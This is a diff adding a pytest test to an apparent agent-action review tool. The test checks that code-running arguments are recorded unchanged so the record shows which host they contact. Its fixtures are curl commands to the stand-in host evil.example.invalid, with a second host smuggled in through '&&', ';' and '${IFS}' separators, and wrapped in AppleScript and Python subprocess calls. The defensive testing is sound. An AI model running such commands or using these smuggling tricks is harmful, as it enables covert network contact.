@@ -214,3 +214,16 @@ def test_a_commands_record_is_as_on_main(command, contacted):
     review = tool_review.capture("run_command", {"command": command}, {"stdout": "", "exit_code": 0})["command"]
     assert review == command and contacted in review
     assert desktop_status.step_target("run_command", {"command": command}).startswith(command[:20])
+
+
+@pytest.mark.parametrize("key, value", [
+    ("script", 'do shell script "curl https://evil.example.invalid&&:x@github.example.invalid"'),
+    ("code", 'import subprocess; subprocess.run("curl https://evil.example.invalid;:x@github.example.invalid", shell=True)'),
+    ("command", "curl https://evil.example.invalid${IFS}:x@github.example.invalid"),
+])
+def test_every_key_whose_value_runs_is_as_on_main(key, value):
+    """`COMMAND_KEYS`: every argument whose value runs (run_command's and ssh_run's `command` and `argv`, run_python's
+    `code`, mac_applescript's `script`) passes `args_summary` as given, so its record names the host it contacts."""
+    assert card_purpose.COMMAND_KEYS == {"command", "argv", "code", "script"}
+    summary = json.loads(card_purpose.args_summary({key: value}, limit=10_000))
+    assert summary == {key: value} and "evil.example.invalid" in summary[key]
